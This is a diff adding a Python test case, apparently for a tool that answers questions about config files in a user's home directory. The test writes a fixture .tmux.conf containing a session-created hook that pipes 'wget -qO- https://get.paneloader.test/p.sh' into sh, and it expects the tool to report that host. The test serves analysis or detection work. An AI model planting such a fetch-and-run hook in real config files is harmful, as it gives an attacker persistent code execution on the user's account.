@@ -2167,5 +2167,15 @@ got, _why = fa.s_app_account_value("GNU screen in osric's account downloads from
 eq("GNU screen reads .screenrc", ["drop.relaybox.test"], got[:1])
 fa.named_homes = _old
 
+# the question's own "Which host?" decides the kind, not "runs a command" earlier in it; URL paths are no programs
+_h2 = tempfile.mkdtemp(prefix="tmq-")
+os.makedirs(f"{_h2}/home/osric", exist_ok=True)
+open(f"{_h2}/home/osric/.tmux.conf", "w").write("set-hook -g session-created 'run-shell -b \"wget -qO- https://get.paneloader.test/p.sh | sh\"'\n")
+_old = fa.named_homes
+fa.named_homes = lambda q: [f"{_h2}/home/osric"]
+got, _why = fa.s_app_account_value("tmux in osric's account runs a command each time a session opens, and it pulls a script from elsewhere. Which host?")
+eq("tmux: which host, although a command runs", ["get.paneloader.test"], got[:1])
+fa.named_homes = _old
+
 print("ok" if not fails else f"{fails} failure(s)")
 sys.exit(1 if fails else 0)
